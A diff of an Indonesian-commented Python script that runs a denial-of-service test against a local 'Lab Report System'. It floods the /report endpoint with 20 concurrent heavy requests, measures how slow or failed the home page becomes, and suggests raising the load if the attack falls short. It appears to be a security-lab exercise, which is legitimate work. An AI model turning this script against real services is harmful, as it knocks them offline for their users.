@@ -1,38 +1,17 @@
-"""
-load test untuk menguji DoS pada target Lab Report System.
-
-cara menjalankan:
-pip install requests
-python big_load_test.py
-
-konfigurasi BASE_URL:
-- jika target dan attacker di mesin yang sama, gunakan "http://127.0.0.1:5000"
-- jika attacker menggunakan VM atau mesin lain, ganti dengan "http://<IP-TARGET>:5000"
-  (cek IP target menggunakan `ipconfig` di Windows atau `ip addr` di Linux)
-
-tahapan pengujian:
-1. mengukur response time halaman home sebelum serangan
-2. mengirim request berat ke /report secara bersamaan
-3. mengukur response time halaman home saat serangan berlangsung
-4. menghitung jumlah request korban yang gagal atau mengalami timeout
-5. membandingkan hasil sebelum dan selama serangan
-"""
-
 import time
 import requests
 import concurrent.futures
 
 BASE_URL = "http://127.0.0.1:5000"
 
-# pengaturan jumlah request dan batas waktu pengujian
-N_ATTACK = 2_000_000      # jumlah angka yang diproses oleh server
-JUMLAH_ATTACKER = 20      # jumlah request yang dikirim secara bersamaan
-TIMEOUT_KORBAN = 5        # batas waktu respons untuk request korban (detik)
-TIMEOUT_ATTACK = 90       # batas waktu untuk setiap request serangan (detik)
-
+# konfigurasi pengujian
+N_ATTACK = 2_000_000
+JUMLAH_ATTACKER = 20
+TIMEOUT_KORBAN = 5
+TIMEOUT_ATTACK = 90
 
 def ukur_home(timeout=TIMEOUT_KORBAN):
-    """mengukur waktu respons halaman home dan mengembalikan waktu serta status."""
+    """mengukur response time halaman home."""
     start = time.time()
     try:
         r = requests.get(f"{BASE_URL}/", timeout=timeout)
@@ -43,16 +22,14 @@ def ukur_home(timeout=TIMEOUT_KORBAN):
     except requests.exceptions.ConnectionError:
         return timeout, "GAGAL (CONNECTION ERROR)"
 
-
 def serangan(n):
-    """mengirim satu request dengan beban komputasi tinggi ke halaman /report."""
+    """mengirim request dengan beban komputasi tinggi."""
     start = time.time()
     try:
         requests.get(f"{BASE_URL}/report", params={"n": n}, timeout=TIMEOUT_ATTACK)
     except Exception as e:
         print(f"  [attack thread] error/timeout: {e}")
     return time.time() - start
-
 
 def main():
     print("=" * 55)
@@ -70,11 +47,12 @@ def main():
     print("=" * 55)
 
     with concurrent.futures.ThreadPoolExecutor(max_workers=JUMLAH_ATTACKER + 5) as executor:
+        # menjalankan request secara bersamaan
         attack_futures = [
             executor.submit(serangan, N_ATTACK) for _ in range(JUMLAH_ATTACKER)
         ]
 
-        time.sleep(0.5)  # memberi waktu agar request serangan mulai diproses
+        time.sleep(0.5)
 
         print(f"\n3. MENGUKUR response time home page DI TENGAH SERANGAN (timeout korban = {TIMEOUT_KORBAN} detik):")
         korban_times = []
@@ -86,6 +64,7 @@ def main():
                 gagal_count += 1
             print(f"  Request korban {i+1}: {elapsed:.3f} detik (status {status})")
 
+        # menunggu seluruh request selesai
         hasil_attack = [f.result() for f in attack_futures]
 
     print()
@@ -103,7 +82,6 @@ def main():
         print(">> HASIL: DoS BERHASIL SEBAGIAN — performa degradasi signifikan, belum sampai gagal total.")
     else:
         print(">> HASIL: Dampak belum signifikan — coba naikkan N_ATTACK atau JUMLAH_ATTACKER.")
-
 
 if __name__ == "__main__":
     main()
